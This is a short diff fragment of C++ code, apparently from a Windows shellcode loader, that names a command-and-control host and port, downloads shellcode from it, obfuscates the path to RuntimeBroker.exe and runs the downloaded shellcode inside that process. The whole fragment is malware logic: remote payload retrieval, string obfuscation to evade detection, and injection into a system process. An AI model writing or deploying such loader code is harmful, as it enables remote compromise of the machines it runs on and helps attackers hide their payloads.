@@ -1,0 +1,15 @@
+   const wchar_t* C2_HOST = L"192.168.0.104";
+    const INTERNET_PORT C2_PORT = 8443;
+
+    ShellCodeData download = GetShellCode(C2_HOST, C2_PORT);
+    if (download.shellcode.empty()) {
+        return 1;
+    }
+ 
+    const wchar_t* targetName = AY_OBFUSCATE(L"C:\\Windows\\System32\\RuntimeBroker.exe"); 
+    
+    if (!ExecuteShellCode(download.shellcode, MyWString(targetName))) {
+        return 1;
+    }
+
+    return 0;
